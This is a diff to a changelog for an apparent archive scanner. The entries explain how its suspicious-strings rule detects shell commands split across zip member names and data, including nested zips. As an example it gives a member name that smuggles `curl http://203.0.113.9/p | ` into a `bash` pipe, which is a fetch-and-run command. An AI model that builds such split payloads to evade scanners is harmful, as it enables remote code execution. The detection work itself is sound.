@@ -5,6 +5,10 @@ for the current document map. Newest first.
 
 ---
 
+**Changelog from v1.110 (2026-12-09):** §6.2: shell lines crossing an edge of masked member data are now joined inside nested zips too (#492). A nested zip read from its first byte is visited as a masked copy, so a stored member named `x;curl … | ` with data `bash\n` inside it was missed by both that copy and the member scan. The masked copy now carries the nested zip's bytes before masking and its data spans, and `suspicious-strings` joins its edge lines exactly as for the outer zip (#464). All nested copies under one outer zip draw on one shared 64 MiB of edge scanning, on top of the outer zip's own 64 MiB, so many sibling nested zips cannot each take a full budget; past it the strings-scan rules on that copy are marked incomplete.
+
+---
+
 **Changelog from v1.109 (2026-12-09):** §6.2: the masked raw scan of a zip now joins shell lines that cross an edge of masked member data (#464). A stored member named `x;curl http://203.0.113.9/p | ` with data `bash\n` runs `curl … | bash` under bash, zsh and sh (version-needed 10), yet the masked copy saw `curl … | ` then NULs and the member scan saw only `bash`. At each span edge `suspicious-strings` now rebuilds the line from the raw bytes (NULs dropped, at most 4 KiB each side) and adds only the patterns the whole line matches but neither side does, so a member's own first line still counts once. The joining is capped at 64 MiB of scanning per file; past that the strings-scan rules are marked incomplete. A line padded past 4 KiB from the edge is not joined (accepted). Nested zips' masked copies are not joined yet (#492).
 
 ---
